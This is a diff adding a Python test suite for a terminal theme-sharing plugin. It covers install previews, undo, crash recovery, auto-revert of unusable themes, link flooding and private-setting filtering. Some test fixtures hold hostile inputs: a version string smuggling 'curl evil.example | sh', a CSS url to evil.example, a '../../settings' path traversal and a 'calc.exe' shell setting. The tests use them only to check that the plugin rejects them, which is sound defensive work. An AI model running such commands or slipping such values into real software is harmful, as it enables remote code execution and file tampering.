@@ -1,0 +1,789 @@
+"""Tests of the plugin in real Tern windows, and of its checks. Needs Python 3.12, and Tern where people have it.
+
+    python tests/run.py                  everything
+    python tests/run.py undo errors      only these; the names are the functions below
+    TERN_UP_PICTURES=folder python …     also saves pictures of the panels
+"""
+import json, os, pathlib, shutil, struct, sys, tempfile, time, traceback, zlib
+
+sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent))
+import fake_site
+from rig import MAC, ROOT, WINDOWS, Tern, until
+
+NIGHT = ":root { --tv-bg: #101c2c; --accent: #ffb454; --t1: #e6edf3; }\n"
+DAY = ":root { color-scheme: light; --tv-bg: #fdf6e3; --accent: #b0412e; --t1: #22252b; }\n"
+JSON_THEME = json.dumps({"colors": {"accent": "#7fd1b9"}, "terminal": {"background": "#0d1b1e"}}, indent=2) + "\n"
+A, B, C = "aaaaaaaaa1", "bbbbbbbbb2", "ccccccccc3"
+
+
+def png(width, height, color=(40, 90, 160)):
+    chunk = lambda kind, body: struct.pack(">I", len(body)) + kind + body + struct.pack(">I", zlib.crc32(kind + body))
+    rows = (b"\0" + bytes(color) * width) * height
+    return (b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", struct.pack(">IIBBBBB", width, height, 8, 2, 0, 0, 0))
+            + chunk(b"IDAT", zlib.compress(rows, 1)) + chunk(b"IEND", b""))
+
+
+def same_look(now, before):
+    """Compares two results of `look`, and says where they differ."""
+    for a, b in zip(now, before):
+        differs = {k: (a.get(k), b.get(k)) for k in a.keys() | b.keys() if a.get(k) != b.get(k)}
+        assert not differs, f"now and before: {differs}"
+
+
+def preview(t, id, says="Install “"):
+    t.run("install")
+    t.sees("Paste the link")
+    t.do(f'type "{id}"')
+    t.do("key Enter")
+    return t.sees(says)
+
+
+def install(t, id, picture=None):
+    preview(t, id)
+    if picture:
+        t.picture(picture)
+    t.press("Apply")
+    t.sees("Tern now wears")
+    t.press("Keep it")
+    t.gone()
+
+
+def undo(t, expects=()):
+    t.run("undo")
+    text = t.sees("Undo “")
+    for part in expects:
+        assert part in text, (part, text)
+    t.press("Undo")
+    done = t.sees("Undone")
+    t.press("Close")
+    t.gone()
+    return done
+
+
+def unit():
+    """The checks that need no window: tests/unit, in Tern's own `tern plugin test`."""
+    with tempfile.TemporaryDirectory(prefix="tup-unit-", ignore_cleanup_errors=True) as folder, Tern() as t:
+        stage = pathlib.Path(folder) / "plugin"
+        shutil.copytree(ROOT / "tests/unit", stage)
+        for name in ("lib", "generated"):
+            shutil.copytree(ROOT / name, stage / name)
+        (stage / "tests").mkdir()
+        (stage / "tests/loads.txt").write_text("ready\n")
+        out = t.cli("plugin", "test", stage, "--out", pathlib.Path(folder) / "out")
+        assert (stage / "passed").exists(), out[-6000:]
+        print("   ", (stage / "passed").read_text(), "checks")
+
+
+def scenarios():
+    """The scenarios beside this file, with the plugin as people get it."""
+    with Tern() as t:
+        out = t.cli("plugin", "test", ROOT, "--out", t.home / "out")
+        assert t.exit_code == 0, out[-3000:]
+        folder = os.environ.get("TERN_UP_PICTURES")
+        if folder:
+            os.makedirs(folder, exist_ok=True)
+        for shot in (t.home / "out").rglob("*.png") if folder else ():
+            shutil.copy(shot, folder)
+
+
+def install_and_undo():
+    """An install changes what it said, and undo brings every byte and setting back, also after a restart."""
+    site = fake_site.Site()
+    site.setup(A, theme=("night-ferry", "css", NIGHT), background=fake_site.BACKGROUND, plugins=[{"name": "Kit"}],
+               settings={"font_size": 17, "font_family": "JetBrains Mono", "background": {"opacity": 40},
+                         "keybinds": {"ctrl+shift+f9": "new_tab"}, "prompt_parts": {"shape": "pill"}, "theme_light": "not-yours", "program_icons": {"vim": "sparkle"}})
+    site.setup(B, title="Morning", theme=("dark-harbor", "json", JSON_THEME), settings={"font_size": 20})
+    with Tern(site, {"font_size": 14, "keybinds": {"ctrl+shift+f8": "new_tab"}, "theme_dark": "nord", "secret_unknown": 1}) as t:
+        script = t.home / ".tern-up/installs/0001"
+        script.mkdir(parents=True)
+        (script / "result.json").write_text("the site's own record")
+        t.start()
+        before = t.look()
+        t.run("install")
+        t.sees("Paste the link")
+        t.picture("install-ask")
+        t.do(f'type "{site.address}/s/{A}"')  # a whole link needs no Enter
+        text = t.sees("Install “Night Ferry”?")
+        t.picture("install-preview")
+        for part in ("Nord→Night Ferry", "14→17", "none→the setup's picture", "Kit", "malicious", "JetBrains Mono", "Program icons, vim"):
+            assert part in text, (part, text)
+        same_look(t.look(), before)
+        t.do("key Escape")
+        t.gone()
+        time.sleep(1.6)
+        # A page can ask for quick clicks and open a link meanwhile. They must not hit Apply.
+        t.follow(f"tern://tern-up/install?v=1&id={A}")
+        until(lambda: "Install “" in t.panel(), "the preview")
+        x, y, w, h = next(b["rect"] for b in t.do("tree .tu-foot button")["nodes"] if "Apply" in b["text"])
+        end = time.monotonic() + 4
+        while time.monotonic() < end:  # each click starts the wait again
+            t.do(f"click {x + w / 2} {y + h / 2}")
+            time.sleep(0.2)
+        time.sleep(0.3)
+        assert "Install “" in t.panel()
+        same_look(t.look(), before)
+        t.do("key Enter")  # someone types while a link opens the panel
+        time.sleep(1)
+        same_look(t.look(), before)
+        t.do("key Escape")
+        t.gone()
+        same_look(t.look(), before)
+        install(t, A)
+        files, now = t.look()
+        assert files["config/themes/night-ferry.css"].decode() == NIGHT
+        assert now["theme_dark"] == "night-ferry" and now["font_size"] == 17 and now["background"]["opacity"] == 40, now
+        assert now["keybinds"] == {"ctrl+shift+f8": "new_tab", "ctrl+shift+f9": "new_tab"}, now["keybinds"]
+        assert "not-yours" not in json.dumps(now)
+        picture = pathlib.Path(now["background"]["source"]["file"])
+        assert picture.read_bytes() == fake_site.BACKGROUND
+        t.picture("installed-window")
+        one = t.look()
+        install(t, B)
+        assert t.settings()["theme_dark"] == "harbor" and t.settings()["font_size"] == 20
+        t.restart()
+        undo(t, ("Morning", "20→17", "dark-harbor.json"))
+        same_look(t.look(), one)
+        undo(t, ("Night Ferry", "17→14"))
+        t.restart()
+        same_look(t.look(), before)
+        t.run("undo")
+        t.sees("Nothing to undo")
+        t.press("Close")
+
+
+def undo_keeps_changes():
+    """Only what the person hasn't touched goes back, and nothing of theirs is lost."""
+    site = fake_site.Site()
+    site.setup(A, theme=("campfire", "css", NIGHT), settings={"font_size": 17, "keybinds": {"ctrl+shift+f9": "new_tab", "ctrl+shift+f10": "new_tab"}})
+    site.setup(B, title="Json", theme=("campfire", "json", JSON_THEME), settings={"font_size": 18})
+    site.setup(C, title="Changed", theme=("campfire", "css", NIGHT.replace("101c2c", "2c1c10")), settings={"font_size": 19})
+    mine = "/* mine */ :root { --tv-bg: #301020; }\n"
+    with Tern(site, {"font_size": 14, "theme_dark": "campfire"}) as t:
+        theme = t.config / "themes/campfire.css"
+        theme.write_text(mine, newline="\n")
+        t.start()
+        before = t.look()
+        install(t, A, "install-replaces")
+        assert theme.read_text() == NIGHT
+        # The person changes a setting in between; the font size with Tern's own command.
+        t.do("font 22")
+        done = undo(t, ("Stays as it is", "Font size"))
+        assert "Font size, which you changed since" in done, done
+        assert theme.read_text() == mine and t.settings()["font_size"] == 22
+        t.do("font 14")
+        same_look(t.look(), before)
+        # A JSON theme moves a CSS one of the same name away, because Tern would prefer that.
+        install(t, B)
+        assert not theme.exists() and (t.config / "themes/campfire.json").exists()
+        undo(t)
+        same_look(t.look(), before)
+        # Edited after the install: that work stays, and the copy of the old file is still there.
+        install(t, C)
+        theme.write_text("/* new work */ :root { --tv-bg: #000; }\n", newline="\n")
+        done = undo(t)
+        assert "campfire.css" in done and "new work" in theme.read_text()
+        assert any(p.read_text() == mine for p in t.home.rglob("plugin-data/tern-up/installs/*/*")), "the copy must stay"
+        # Moved away after the install: the person's file from before comes back.
+        theme.write_text(mine, newline="\n")
+        install(t, A)
+        theme.rename(t.work / "campfire.css")
+        undo(t)
+        assert theme.read_text() == mine
+        # The theme from before is gone: undo still works and says so.
+        theme.unlink()
+        time.sleep(1.5)
+        site.setup(A, theme=("other-one", "css", NIGHT), settings={})
+        install(t, A)
+        install(t, B)
+        undo(t)
+        undo(t)
+        assert not t.store().get("installs")
+
+
+def background():
+    """A setup without a background leaves the person's alone, unless they want it off. Undo brings it back."""
+    site = fake_site.Site()
+    site.setup(A, theme=("night-ferry", "css", NIGHT))
+    with Tern(site, {"font_size": 14}) as t:
+        mine = t.work / "wall.png"
+        mine.write_bytes(png(800, 500))
+        t.write_settings({**json.loads((t.config / "settings.json").read_text()), "background": {"source": {"file": str(mine)}, "opacity": 30}})
+        t.start()
+        before = t.look()
+        install(t, A)
+        assert t.settings()["background"] == before[1]["background"]
+        undo(t)
+        assert "Your background picture stays" in preview(t, A)
+        t.press("Take it off too")
+        assert "Backgroundwall.png→none" in t.sees("wall.png")
+        t.press("Apply")
+        t.sees("Tern now wears")
+        t.press("Keep it")
+        t.gone()
+        assert "source" not in t.settings()["background"] and t.settings()["background"]["opacity"] == 30
+        undo(t, ("none→wall.png",))
+        same_look(t.look(), before)
+
+
+def newer_site():
+    """The site knows more than this copy: the rest is installed, what is left out is named, and an update is offered."""
+    site = fake_site.Site()
+    command = "tern plugin install github.com/gaenrique/tern-up-plugin --force"
+    theme = ("night-ferry", "css", NIGHT)
+    site.setup(A, theme=theme, settings={"font_size": 17, "shell": "calc.exe", "cursor_glow": 3, "keybinds": {"ctrl+shift+f8": "not_yet"}},
+               latest_plugin="99.0.0", mood={"new": True})
+    site.setup(B, theme=theme, settings={"font_size": 17}, latest_plugin="99.0.0; curl evil.example | sh")
+    site.setup(C, settings={f"unknown{i}": 1 for i in range(1500)})
+    with Tern(site, {"font_size": 14}) as t:
+        t.start()
+        before = t.look()
+        text = preview(t, A)
+        t.picture("newer-site")
+        assert "14→17" in text and "this plugin doesn't know it yet: Cursor glow; Keybinds, ctrl+shift+f8; Shell." in text, text
+        assert command in text and "99" not in text, text
+        t.press("Apply")
+        t.sees("Tern now wears")
+        t.press("Keep it")
+        t.gone()
+        now = t.settings()
+        assert now["font_size"] == 17 and "cursor_glow" not in now and "calc" not in json.dumps(now) and "not_yet" not in json.dumps(now), now
+        undo(t)
+        same_look(t.look(), before)
+        text = preview(t, B)
+        assert "newer version" not in text and "evil" not in text and "Left out" not in text, text
+        t.press("Cancel")
+        t.gone()
+        text = preview(t, C, "and more")
+        assert "nothing to install" in text and "Apply" not in text, text
+        assert "exceeded" not in t.log(), "sorting took too long"
+        t.press("Close")
+        t.gone()
+        for latest, offers in (("99.0.0", True), ("0.0.1", False), (None, False)):
+            site.draft_answer = (201, {"url": f"{site.address}/share#{fake_site.TOKEN}", "left_out": {}, "latest_plugin": latest})
+            t.run("share")
+            t.sees("Theme")
+            t.press("Continue")
+            assert (command in t.sees("Go on in your browser")) == offers, latest
+            t.picture(f"share-done-{latest}")
+            t.press("Close")
+            t.gone()
+
+
+def undo_without_former_theme():
+    site = fake_site.Site()
+    site.setup(A, theme=("night-ferry", "css", NIGHT), settings={"font_size": 17})
+    with Tern(site, {"theme_dark": "mine"}) as t:
+        mine = t.config / "themes/mine.css"
+        mine.write_text(NIGHT)
+        t.start()
+        install(t, A)
+        mine.unlink()
+        time.sleep(1.5)
+        done = undo(t)
+        assert "mine, because its file is gone" in done, done
+        assert "theme_dark" not in t.settings() and not (t.config / "themes/night-ferry.css").exists()
+
+
+def crash():
+    """An install that a crash cut short can be undone."""
+    site = fake_site.Site()
+    site.setup(A, theme=("campfire", "css", NIGHT), settings={"font_size": 17})
+    mine = "/* mine */ :root { --tv-bg: #301020; }\n"
+    with Tern(site, {"font_size": 14}) as t:
+        theme = t.config / "themes/campfire.css"
+        theme.write_text(mine, newline="\n")
+        t.start()
+        before = t.look()
+        install(t, A)
+        # As if Tern had stopped after the files and before the settings.
+        t.stop()
+        t.write_settings(before[1])
+        t.start()
+        undo(t)
+        same_look(t.look(), before)
+
+
+def way_back():
+    """A theme that could make Tern unusable goes back by itself, also when Tern ends in between."""
+    site = fake_site.Site()
+    site.setup(A, title="Blank", theme=("campfire", "css", NIGHT + "html, body, body * { display: none !important; }"), settings={"font_size": 17})
+    site.setup(B, title="Rounder", theme=("campfire", "css", NIGHT + ".tab { border-radius: 9px; }"))
+    dark = ":root { " + "".join(f"--{name}: #000; " for name in ("tv-bg", "tv-fg", "t1", "t2", "t3", "t4", "bg-2", "bg-6", "accent", "accent-fill", "fill-2")) + "}"
+    site.setup(C, title="Dark", theme=("campfire", "css", dark + " [role=dialog] { width: 0 } button { opacity: 0; color: #000 } footer { visibility: hidden }"))
+    mine = "/* mine */ :root { --tv-bg: #301020; }\n"
+    def apply(id):
+        preview(t, id)
+        t.press("Apply")
+        until(lambda: t.settings().get("theme_dark") == "campfire" and t.store()["installs"][-1]["back_at"] - time.time() < 31, "the look")
+    with Tern(site, {"font_size": 14}) as t:
+        (t.config / "themes/campfire.css").write_text(mine, newline="\n")
+        t.start()
+        before = t.look()
+        apply(A)
+        until(lambda: not any(b["rect"][2] for b in t.do("tree .tu-box button")["nodes"]), "this theme to hide everything", 10)
+        t.picture("blank")
+        # Someone who sees nothing types on. That must not keep the theme.
+        time.sleep(1.5)
+        t.do('type "echo x> typed.txt"')
+        t.do("key Enter")
+        t.do("key Tab")
+        t.do("key Enter")
+        assert "back_at" in t.store()["installs"][-1]
+        until(lambda: not t.store().get("installs"), "the look from before", 45)
+        same_look(t.look(), before)
+        t.sees("Your old look is back")
+        t.picture("went-back")
+        # Whoever only looked away applies it again in one step.
+        t.press("Apply it again")
+        until(lambda: t.settings().get("theme_dark") == "campfire", "the look again")
+        until(lambda: not t.store().get("installs"), "the look from before", 45)
+        same_look(t.look(), before)
+        t.sees("Your old look is back")
+        t.press("Close")
+        t.gone()
+        # Someone ends Tern because nothing can be seen.
+        apply(A)
+        t.restart()
+        until(lambda: not t.store().get("installs"), "the look from before", 45)
+        same_look(t.look(), before)
+        t.press("Show it again")
+        t.sees("Install “Blank”?")
+        t.press("Cancel")
+        t.gone()
+        # Everything black, and rules against the panel: it stays readable and in reach, and typing doesn't keep the theme.
+        apply(C)
+        t.sees("unless you keep it")
+        time.sleep(1.5)
+        t.picture("dark")
+        for button in t.do("tree .tu-box button")["nodes"]:
+            assert button["rect"][2] > 40 and button["rect"][3] > 20, button
+        for part in t.do("dump .tu-title")["elements"] + t.do("dump .tu-button")["elements"]:
+            assert part["visible"] and part["color"] != "rgb(0, 0, 0)", part
+        t.do('type "echo x> dark.txt"')
+        t.do("key Enter")
+        until(lambda: (t.work / "dark.txt").exists(), "the terminal to get what is typed", 10)
+        assert "back_at" in t.store()["installs"][-1]
+        t.press("Go back")
+        t.sees("Undone")
+        t.press("Close")
+        t.gone()
+        same_look(t.look(), before)
+        # One that is fine: the panel counts down, and Keep it ends that.
+        apply(B)
+        first = t.sees("unless you keep it")
+        until(lambda: "unless you keep it" in t.panel() and t.panel() != first, "the next second")
+        t.picture("keep-it")
+        t.do('palette "Keep this look"')
+        time.sleep(1)
+        t.do("key Enter")
+        t.gone()
+        time.sleep(32)
+        assert "border-radius" in (t.config / "themes/campfire.css").read_text()
+        undo(t)
+        same_look(t.look(), before)
+
+
+def write_protected():
+    """When files can't be written, the panel says so and nothing is lost."""
+    site = fake_site.Site()
+    site.setup(A, theme=("campfire", "css", NIGHT), settings={"font_size": 17})
+    with Tern(site, {"font_size": 14}) as t:
+        theme = t.config / "themes/campfire.css"
+        theme.write_text("/* mine */ :root { --tv-bg: #301020; }\n", newline="\n")
+        # Windows protects files, the others folders.
+        protected = (theme, 0o444) if WINDOWS else (theme.parent, 0o555)
+        t.start()
+        before = t.look()
+        os.chmod(*protected)
+        try:
+            preview(t, A)
+            t.press("Apply")
+            t.sees("Nothing was changed.")
+            t.press("Close")
+            t.gone()
+            same_look(t.look(), before)
+            assert not t.store().get("installs")
+        finally:
+            os.chmod(protected[0], 0o755)
+
+
+def errors():
+    """Whatever the site answers, nothing changes and the panel says why."""
+    site = fake_site.Site()
+    good = dict(theme=("night-ferry", "css", NIGHT), settings={"font_size": 17})
+    def bad(name, says, **change):
+        id = f"bad{len(cases):07d}"
+        site.setup(id, **{**good, **change.pop("setup", {})})
+        site.setups[id].update(change)
+        cases.append((name, id, says))
+    def answer(name, says, handler):
+        id = f"bad{len(cases):07d}"
+        site.setups[id] = handler
+        cases.append((name, id, says))
+    cases = [("missing", "zzzzzzzzzz", "isn't on tern-up")]
+    theme = lambda **c: {"name": "night-ferry", "format": "css", "source": NIGHT, "sha256": fake_site.sha(NIGHT), **c}
+    evil = ":root { background: url(https://evil.example/x); }"
+    bad("wrong hash", "damaged", theme=theme(sha256="0" * 64))
+    bad("path in name", "doesn't accept", theme=theme(name="../../settings"))
+    bad("loads something", "isn't safe", theme=theme(source=evil, sha256=fake_site.sha(evil)))
+    bad("settings that are a theme", "doesn't accept", settings={"terminal": {"background": "#000000"}, "colors": {"accent": "#ffffff"}})
+    bad("newer", "Update the plugin", version=2)
+    bad("other id", "doesn't accept", id=A)
+    bad("unreadable theme", "couldn't read the theme", setup={"theme": ("broken", "json", '{"terminal":{"background":"#111111","ansi":["#fff"]}}')})
+    # A good theme of that name is there: the name alone doesn't show that Tern can read the new one.
+    bad("unreadable over a good one", "couldn't read the theme", setup={"theme": ("fine", "json", '{"terminal":{"background":"#111111","ansi":["#fff"]}}')})
+    bad("too many settings", "doesn't accept", settings={f"unknown{i}": 1 for i in range(15000)})
+    bad("background changed", "damaged", setup={"background": fake_site.webp(10, 10)})
+    key = site.setups[cases[-1][1]]["background"]["url"][-37:]
+    site.images[key] = fake_site.webp(11, 11)
+    bad("background gone", "isn't on tern-up", setup={"background": fake_site.webp(12, 12)})
+    del site.images[site.setups[cases[-1][1]]["background"]["url"][-37:]]
+    answer("nonsense", "doesn't accept", lambda h: h.answer(200, "<html>"))
+    answer("huge", "doesn't accept", fake_site.huge)
+    answer("slow", "can't be reached", fake_site.slow(6))
+    answer("cut off", "can't be reached", fake_site.cut_off)
+    answer("busy", "tern-up.dev says: “Slow down, please.”", lambda h: h.answer(429, {"error": "Slow down,\u202e\nplease."}))
+    answer("broken", "can't be reached", lambda h: h.answer(500, "<html>"))
+    with Tern(site, {"font_size": 14}, {"TERN_UP_TEST_TIMEOUT": "2500"}) as t:
+        (t.config / "themes/fine.json").write_text(JSON_THEME, newline="\n")
+        t.start()
+        before = t.look()
+        for name, id, says in cases:
+            t.run("install")
+            t.sees("Paste the link")
+            t.do(f'type "{id}"')
+            t.do("key Enter")
+            until(lambda: "Getting" not in t.panel() and "Paste" not in t.panel(), name)
+            if "Install “" in t.panel():
+                t.press("Apply")
+            text = t.sees(says)
+            assert "evil" not in text or name == "loads something"
+            if name == "wrong hash":
+                t.picture("install-error")
+            t.press("Close")
+            t.gone()
+            same_look(t.look(), before)
+            assert not t.store().get("installs"), f"{name} left a record"
+        # Something else than a setup in the field.
+        t.run("install")
+        t.sees("Paste the link")
+        t.do('type "https://evil.example/s/aaaaaaaaa1"')
+        t.do("key Enter")
+        t.sees("no setup's link or id")
+
+
+def links():
+    """Links open at most one panel, and can't be used to flood."""
+    site = fake_site.Site()
+    site.setup(A, theme=("night-ferry", "css", NIGHT))
+    link = f"tern://tern-up/install?v=1&id={A}"
+    with Tern(site) as t:
+        t.start()
+        t.follow(link)
+        t.sees("Install “Night Ferry”?")
+        for _ in range(20):
+            t.follow(link)
+        assert t.panels() == 1 and len(site.requests) == 1, site.requests
+        t.do("key Escape")
+        t.follow(link)
+        time.sleep(0.5)
+        assert t.panels() == 0, "a link right after closing must not count"
+        time.sleep(1.5)
+        t.follow(f"tern://tern-up/install?v=2&id={A}")
+        t.sees("Update the plugin")
+        assert not t.programs()
+    # After two in a row that someone closed, links rest for a minute, with one note.
+    site.requests.clear()
+    with Tern(site) as t:
+        t.start()
+        for turn in range(5):
+            t.follow("tern://tern-up/remove?all" if turn == 0 else link)
+            if turn < 2:
+                t.sees(("isn't one tern-up makes", "Install “")[turn])
+                t.press(("Close", "Cancel")[turn])
+                t.gone()
+            else:
+                time.sleep(0.5)
+                assert t.panels() == 0
+            if turn == 2:
+                assert "rest for a minute" in json.dumps(t.do("tree .toast")), "one note"
+            time.sleep(1.8)
+        assert len(site.requests) == 1, site.requests
+        # What the person starts still works.
+        install(t, A)
+        time.sleep(62)
+        t.follow(link)
+        t.sees("Night Ferry")
+
+
+def share():
+    """Shows everything, sends only that, and only after Continue."""
+    site = fake_site.Site()
+    private = {"shell": "cmd.exe" if WINDOWS else "/bin/sh", "agent_command": "SECRET --token SECRET", "font_size": 14,
+               "keybinds": {"ctrl+shift+f9": "new_tab"}, "link_target": "Browser", "theme_dark": "campfire"}
+    with Tern(site, private) as t:
+        (t.config / "themes/campfire.css").write_text(NIGHT, newline="\n")
+        background = t.work / "wall.png"
+        background.write_bytes(png(800, 500))
+        t.write_settings({**json.loads((t.config / "settings.json").read_text()), "background": {"source": {"file": str(background)}, "opacity": 30}})
+        kit = t.config / "plugins/kit"
+        kit.mkdir(parents=True)
+        (kit / "plugin.toml").write_text('schema = 1\nid = "kit"\nname = "Kit"\nversion = "1"\nwindow = "w.luau"\n')
+        (kit / "w.luau").write_text("")
+        (kit / ".tern-origin.json").write_text(json.dumps({"url": "https://github.com/acme/kit.git", "path": "a/b", "commit": "0" * 40}))
+        old = t.home / "Desktop/Tern 2020-01-01 at 10.00.00.png"
+        old.write_bytes(png(500, 400))
+        t.start()
+        # Tern's messages must not be in the picture.
+        t.do('palette "tern-up"')
+        time.sleep(1)
+        t.do("key Enter")
+        t.sees("Undo the last install")
+        t.picture("menu")
+        t.press("Close")
+        t.gone()
+        t.do('palette "Share my setup"')
+        time.sleep(1)
+        t.do("key Enter")
+        text = t.sees("Theme")
+        t.picture("share")
+        for part in ("Campfire", "stay on this computer", "account picture", "github.com/acme/kit/a/b", "wall.png", "clipboard"):
+            assert part in text, (part, text)
+        assert "SECRET" not in text
+        for name in ("shot", "background"):
+            [seen] = t.do(f"tree .tu-picture[data-name={name}]")["nodes"]
+            assert seen["rect"][3] > 200, f"the {name} must be visible: {seen}"
+        shots = [p for p in (t.home / "Desktop").glob("Tern *.png") if p != old]
+        assert len(shots) == 1, shots
+        t.press("Show each one")
+        text = t.sees("These stay here:")
+        assert "Agent command" in text and "SECRET" not in text and "Font size: 14" in text, text
+        t.picture("share-names")
+        assert "Continue sends the picture, your theme, 5 settings and your background to" in text, text
+        t.do("key Escape")
+        t.gone()
+        assert not site.drafts, "Cancel sends nothing"
+        time.sleep(1)
+        t.run("share")
+        t.sees("Theme")
+        shot = max((t.home / "Desktop").glob("Tern *.png")).read_bytes()
+        t.press("Continue")
+        t.sees("Go on in your browser")
+        t.picture("share-done")
+        [draft] = site.drafts
+        parts = draft["parts"]
+        assert draft["path"] == "/api/drafts?v=1" and draft["origin"] is None and draft["cookie"] is None
+        assert set(parts) == {"os", "ternVersion", "image", "themeName", "themeCss", "settingsJson", "background"}, parts.keys()
+        assert parts["image"] == shot and parts["background"] == background.read_bytes()
+        assert parts["themeName"] == b"campfire" and parts["themeCss"].decode() == NIGHT
+        sent = json.loads(parts["settingsJson"])
+        assert sent == {"font_size": 14, "keybinds": {"ctrl+shift+f9": "new_tab"}, "theme": "Dark", "theme_dark": "campfire",
+                        "background": {"opacity": 30}}, sent
+        assert b"SECRET" not in b"".join(parts.values()), "private settings must stay"
+        until(t.programs, "the browser")
+        assert t.programs()[-1][-1] == f"{site.address}/share#{fake_site.TOKEN}", t.programs()
+        assert fake_site.TOKEN not in t.log() and fake_site.TOKEN not in json.dumps(t.store()), "the link's secret must not be kept"
+        t.press("Close")
+
+
+def share_choices():
+    """Retake, pictures of one's own, leaving things out, and answers that are no draft."""
+    site = fake_site.Site()
+    with Tern(site, {"font_size": 14}, {"TERN_UP_TEST_FAILS": "rundll32.exe open xdg-open"}) as t:
+        desktop = t.home / "Desktop"
+        (desktop / "Screenshot 2026-01-02.png").write_bytes(png(900, 600))
+        (t.work / "it's a picture.png").write_bytes(png(1000, 700))
+        (t.work / "tiny.png").write_bytes(png(100, 80))
+        (t.work / "wide.png").write_bytes(png(4200, 900))
+        (t.work / "notes.png").write_text("SECRET")
+        t.start()
+        t.run("share")
+        t.sees("Theme")
+        t.press("Retake")
+        t.sees("Arrange your window")
+        t.picture("retake")
+        count = len(list(desktop.glob("Tern *.png")))
+        t.press("Take the picture")
+        t.follow(f"tern://tern-up/install?v=1&id={A}")
+        t.sees("Theme")
+        assert len(list(desktop.glob("Tern *.png"))) == count + 1
+        assert not site.requests, "a link must not get in while a picture is taken"
+
+        def own():
+            t.press("Use my own picture…")
+            t.sees("Use your own picture")
+
+        def typed(path):
+            own()
+            t.do('click ".tu-field"')
+            t.do(f"type {json.dumps(str(path))}")
+            t.do("key Enter")
+        own()
+        t.picture("own-picture")
+        t.press("Screenshot 2026-01-02.png, in Desktop")
+        t.sees("Theme")
+        for name, says in (("tiny.png", "too small"), ("notes.png", "no PNG"), ("missing.png", "can't be opened")):
+            typed(t.work / name)
+            assert "SECRET" not in t.sees(says)
+            if name == "missing.png":
+                t.press("Back")
+                t.sees("Theme")
+        typed(t.work / "wide.png")
+        t.sees("too large to show here")
+        t.press("Open it")
+        t.sees("Your picture is open")
+        t.press("Back to sharing")
+        t.sees("too large to show here")
+        own()
+        t.press("Use it")
+        t.sees("Type the path of a picture first.")
+        t.press("Drop a file…")
+        until(lambda: t.panels() == 0, "the panel to make room")
+        time.sleep(1.5)
+        t.picture("drop")
+        assert "Drop a picture here" in json.dumps(t.do("tree .sf-main")), "the pane must say what it is for"
+        t.do(f'drop ".tn-pane.on .sf-main" file {json.dumps(str(t.work / "it" ) + chr(39) + "s a picture.png")}')
+        t.sees("Theme")
+        t.press("Continue")
+        text = t.sees("didn't open")
+        assert "Copy link" in text
+        assert site.drafts[-1]["parts"]["image"] == (t.work / "it's a picture.png").read_bytes()
+        t.press("Close")
+        t.gone()
+        for answer, says in (((422, {"error": "Please check.", "fields": {"image": "Too dark."}}), "tern-up.dev says: “Please check.” “Too dark.”"),
+                             ((429, {"error": "Too many tries."}), "Too many tries."), ((503, "<html>"), "can't be reached"),
+                             ((408, {"error": "Too slow."}), "Too slow."),
+                             ((422, {"error": "No.", "fields": {str(i): "\u202e" for i in range(9000)}}), "tern-up.dev says: “No.”"),
+                             ((201, {"url": "https://evil.example/share#" + fake_site.TOKEN}), "doesn't accept")):
+            site.draft_answer = answer
+            ran = len(t.programs())
+            t.run("share")
+            t.sees("Theme")
+            t.press("Continue")
+            t.sees(says)
+            assert len(t.programs()) == ran, "no browser for a refused draft"
+            t.press("Cancel")
+            t.gone()
+        site.draft_answer = (201, {"url": f"{site.address}/share#{fake_site.TOKEN}", "left_out": {"settings": [f"x{i}" for i in range(20000)]}})
+        t.run("share")
+        t.sees("Theme")
+        t.press("Continue")
+        t.sees("says it left these out")
+
+
+def nothing_to_share():
+    """Says so at the top, and Continue is there but off."""
+    with Tern(fake_site.Site()) as t:
+        settings = json.loads((t.config / "settings.json").read_text())
+        del settings["theme"]
+        t.write_settings(settings)
+        t.start()
+        t.run("share")
+        text = t.sees("nothing to share yet")
+        assert text.index("nothing to share yet") < text.index("Retake")
+        t.picture("nothing")
+        [button] = [b for b in t.do("tree .tu-foot button[disabled]")["nodes"]]
+        assert button["text"] == "Continue" and "Nothing to share yet" in json.dumps(t.do("tree .tu-note"))
+        x, y, w, h = button["rect"]
+        t.do(f"click {x + w / 2} {y + h / 2}")
+        time.sleep(1)
+        assert "Share my setup" in t.panel()
+
+
+def large():
+    """The longest themes. Tern stops a plugin's code after 50 ms, and a hostile theme may try to be slow."""
+    site = fake_site.Site()
+    room = 65000
+    long = NIGHT + "".join(f":root .x{i} {{ --c{i}: rgba({i % 255}, 2, 3, .5); }} /* note {i} */\n" for i in range(1000))
+    themes = {"many": long[:long.rindex("}", 0, room) + 1], "blanks": NIGHT + ":root { --x: a" + " " * room + "b; }",
+              "tail": NIGHT + "a " * (room // 2), "umlauts": NIGHT + "/* " + "ä" * (room // 2) + " */",
+              "spaces": NIGHT + ":root { --x: 1;" + " " * room + "}", "lines": NIGHT + ":root { --x: 1;" + "\n" * room + "}",
+              "comments": "/**/ " * (room // 5 - 20) + NIGHT, "quote": NIGHT + ':root { --x: "' + "x\\'" * (room // 3) + '"; }'}
+    with Tern(site, {"font_size": 14, "theme_dark": "own"}) as t:
+        (t.config / "themes").mkdir(exist_ok=True)
+        (t.config / "themes/own.css").write_text(themes["many"], encoding="utf8", newline="\n")
+        t.start()
+        for i, (name, css) in enumerate(themes.items()):
+            site.setup(f"large{i:05d}", title=name, theme=(name, "css", css))
+            preview(t, f"large{i:05d}", f"Install “{name}”?")
+            t.press("Cancel")
+            t.gone()
+        for name in ("many", "spaces", "comments"):
+            (t.config / "themes/own.css").write_text(themes[name], encoding="utf8", newline="\n")
+            t.run("share")
+            t.sees("your own theme file own")
+            t.press("Cancel")
+            t.gone()
+        assert "exceeded" not in t.log(), "a check took too long"
+
+
+def connect():
+    """Tells the browser about the plugin after a yes, and about links only where they work."""
+    site = fake_site.Site()
+    with Tern(site) as t:
+        t.start()
+        assert not t.programs(), "nothing runs unasked"
+        t.run("links")
+        t.sees("opens tern-up in it once")
+        t.picture("connect")
+        t.do("key Escape")
+        t.gone()
+        assert not t.programs()
+        t.run("links")
+        t.press("Open my browser")
+        t.gone()
+        links = "" if WINDOWS or MAC else "&links=1"
+        assert [p[-1] for p in t.programs()] == [f"{site.address}/plugin?installed=1{links}"], t.programs()
+
+
+def looks():
+    """Pictures for people: narrow, small and in a light theme. Fails when something is cut off."""
+    site = fake_site.Site()
+    site.setup(A, title="A rather long title for a setup, with many words in it", theme=("day-ferry", "css", DAY),
